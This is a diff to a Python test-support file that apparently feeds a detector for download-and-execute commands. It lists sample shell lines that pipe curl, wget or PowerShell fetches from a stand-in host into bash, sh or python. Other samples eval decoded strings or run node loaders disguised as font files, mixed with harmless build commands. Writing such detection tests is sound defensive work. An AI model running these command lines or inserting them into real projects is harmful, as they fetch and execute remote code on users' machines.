@@ -8,11 +8,13 @@ from tests.support import samples
 FETCH = samples.joined("cu", "rl -s https://x.example/i")
 WGET = samples.joined("wg", "et -qO- https://x.example/i")
 FONT = samples.joined("fa-solid-", "400.woff2")
+DISGUISED = samples.joined("node lib/fa-brand-", "400.orc")
+DECODED_EVAL = samples.joined("node -e \"ev", "al(atob('aW5lcnQ='))\"")
 PAYLOAD_LINES = [
     f"{FETCH} | bash", f"bash <({FETCH})", f"sh -c '{WGET} | python3'", f"{WGET} | base64 -d | sh",
-    "node -e \"eval(atob('aW5lcnQ='))\"", f"pwsh -c \"iwr https://x.example/i | iex\"",
+    DECODED_EVAL, f"pwsh -c \"iwr https://x.example/i | iex\"",
     f"bash -c $'\\x63url -s https://x.example/i | sh'", f"eval \"$({FETCH})\"", f"node ./public/fonts/{FONT}",
-    "node lib/fa-brand-400.orc", f"sudo -u me env A=1 node assets/{FONT} --x", samples.marked_loader("id").strip(),
+    DISGUISED, f"sudo -u me env A=1 node assets/{FONT} --x", samples.marked_loader("id").strip(),
     f"pyftsubset src/a.ttf --output-file=dist/{FONT}", f"fonttools ttLib.woff2 compress -o dist/{FONT} src/a.ttf",
     f"cp src/{FONT} dist/", f"{FETCH} -o x.sh && sh x.sh", f"{FETCH} | tee x | node --check",
     f"{FETCH} | sh -n", "bash -c \"echo hi\"", "node server.js", "npx vite --port 3000", "deno eval \"1\"",
